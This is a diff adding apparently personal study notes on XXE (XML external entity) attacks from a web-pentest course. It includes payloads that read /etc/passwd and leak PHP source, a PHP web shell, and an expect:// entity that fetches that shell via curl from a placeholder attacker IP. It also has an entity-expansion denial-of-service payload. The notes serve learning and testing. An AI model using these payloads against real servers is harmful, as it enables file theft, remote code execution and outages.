@@ -75,5 +75,124 @@ Once we define an entity, it can be referenced in an XML document between an amp
 ]>
 ```
 
+---
 # Local File Disclosure
+
+Suppose we can define new entities and have them displayed on the web page. In that case, we should be able to define external entities and make them reference a local file, which, when displayed, show us the content of that file on the back-end server.
+
+## Identifying
+
+```ad-tldr
+Find any webpage that accept an XML user input.
+
+---
+
+You can try to change the `Content-Type` of any request as well (e.g. From `json` to `xml`)
+
+```
+
+![[XXE - Identifying - 1.png]]
+
+We can see from the request above that it's using XML to transfer data.
+
+We can try to create an external entity and try to reference it in the request
+
+![[XXE - Identify - 2.png]]
+
+```xml
+<!DOCTYPE email [
+	<!ENTITY company "Inlane Freight">
+]>
+```
+
+```ad-important
+Some web applications may default to a JSON format in HTTP request, but may still accept other formats, including XML. So, even if a web app sends requests in a JSON format, we can try changing the `Content-Type` header to `application/xml`, and then convert the JSON data to XML with an [online tool](https://www.convertjson.com/json-to-xml.htm). If the web application does accept the request with XML data, then we may also test it against XXE vulnerabilities, which may reveal an unanticipated XXE vulnerability.
+```
+
+## Reading Sensitive Files
+
+```xml
+<!DOCTYPE email [
+  <!ENTITY company SYSTEM "file:///etc/passwd">
+]>
+```
+
+## Reading Source Code
+
+```xml
+<!DOCTYPE email [
+  <!ENTITY company SYSTEM "php://filter/convert.base64-encode/resource=index.php">
+]>
+```
+
+## Remote Code Execution with XXE
+
+We may be able to gain code execution over the remote server. The methods could be techniques such us:
+- Stealing `ssh` keys.
+- Utilize a hash stealing method  in Windows-based web applications, by making a call to our server.
+
+We may be able to execute commands on PHP-based web applications through the `PHP://expect` filter, this requires the PHP `expect` module to be installed and enabled.
+
+```sh
+echo '<?php system($_REQUEST["cmd"]);?>' > shell.php
+```
+
+```xml
+<?xml version="1.0"?>
+<!DOCTYPE email [
+  <!ENTITY company SYSTEM "expect://curl$IFS-O$IFS'OUR_IP/shell.php'">
+]>
+<root>
+<name></name>
+<tel></tel>
+<email>&company;</email>
+<message></message>
+</root>
+```
+
+```ad-warning
+We replaced all spaces in the above XML code with `$IFS`, to avoid breaking the XML syntax. Furthermore, many other characters like `|`, `>`, and `{` may break the code, so we should avoid using them.
+```
+
+```ad-info
+The expect module is not enabled/installed by default on modern PHP servers, so this attack may not always work. This is why XXE is usually used to disclose sensitive local files and source code, which may reveal additional vulnerabilities or ways to gain code execution.
+```
+
+## Other XXE Attacks
+#### SSRF via XXE
+We can enumerate local open ports and access their pages , among other restricted pages, through the XXE vulnerability.
+#### DDoS via XXE
+
+```xml
+<?xml version="1.0"?>
+<!DOCTYPE email [
+  <!ENTITY a0 "DOS" >
+  <!ENTITY a1 "&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;">
+  <!ENTITY a2 "&a1;&a1;&a1;&a1;&a1;&a1;&a1;&a1;&a1;&a1;">
+  <!ENTITY a3 "&a2;&a2;&a2;&a2;&a2;&a2;&a2;&a2;&a2;&a2;">
+  <!ENTITY a4 "&a3;&a3;&a3;&a3;&a3;&a3;&a3;&a3;&a3;&a3;">
+  <!ENTITY a5 "&a4;&a4;&a4;&a4;&a4;&a4;&a4;&a4;&a4;&a4;">
+  <!ENTITY a6 "&a5;&a5;&a5;&a5;&a5;&a5;&a5;&a5;&a5;&a5;">
+  <!ENTITY a7 "&a6;&a6;&a6;&a6;&a6;&a6;&a6;&a6;&a6;&a6;">
+  <!ENTITY a8 "&a7;&a7;&a7;&a7;&a7;&a7;&a7;&a7;&a7;&a7;">
+  <!ENTITY a9 "&a8;&a8;&a8;&a8;&a8;&a8;&a8;&a8;&a8;&a8;">        
+  <!ENTITY a10 "&a9;&a9;&a9;&a9;&a9;&a9;&a9;&a9;&a9;&a9;">        
+]>
+<root>
+<name></name>
+<tel></tel>
+<email>&a10;</email>
+<message></message>
+</root>
+```
+
+```ad-warning
+This no longer works on modern web servers such as **Apache**, as they protect against entity self-reference.
+```
+
+
+---
+# Advanced File Disclosure
+
+## Advanced Exfiltration with CDATA
 
